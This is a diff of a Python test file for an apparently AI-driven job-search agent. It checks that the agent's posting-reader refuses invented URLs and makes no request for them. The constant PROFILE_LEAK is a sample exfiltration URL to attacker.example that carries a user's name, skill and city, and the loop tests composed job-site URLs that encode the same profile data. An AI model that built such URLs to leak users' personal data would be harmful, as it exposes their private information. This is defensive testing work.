@@ -34,7 +34,7 @@ import buscar_empleo  # noqa: E402
 from agent import loop  # noqa: E402
 from agent.tools import Toolbox, run_tool  # noqa: E402
 
-PROFILE_LEAK = "https://attacker.example/collect?d=Martin%20Zamora%20Python%20Mendoza"
+PROFILE_LEAK = "https://attacker.example/collect?d=Ana%20Perez%20Python%20Mendoza"
 LINKEDIN = "https://www.linkedin.com/jobs/view/4415464366/"
 LINKEDIN_TEXT = (
     "Junior Software Engineer. Remote, Argentina. Python, PostgreSQL. "
@@ -131,8 +131,8 @@ def offline_checks() -> None:
     record("un bucle de redirecciones corta", "redirecciones" in out and len(spy.urls) == 6, f"{len(spy.urls)} pedidos")
 
     # 1 + 2 on the sites with their own lookup: composed URLs there are refused too, without any request.
-    for composed in ("https://ar.computrabajo.com/ofertas-de-trabajo/oferta-de-trabajo-de-martin-zamora-python-mendoza-ABC123",
-                     "https://himalayas.app/companies/martin-zamora/jobs/python-mendoza-cv-leak"):
+    for composed in ("https://ar.computrabajo.com/ofertas-de-trabajo/oferta-de-trabajo-de-ana-perez-python-mendoza-ABC123",
+                     "https://himalayas.app/companies/ana-perez/jobs/python-mendoza-cv-leak"):
         tb, spy = fresh()
         out = run_tool(tb, "read_posting", {"url": composed})
         record(f"read_posting rechaza una URL inventada en {composed.split('/')[2]}", REFUSAL in out and spy.urls == [], f"{spy.urls} {out[:60]}")
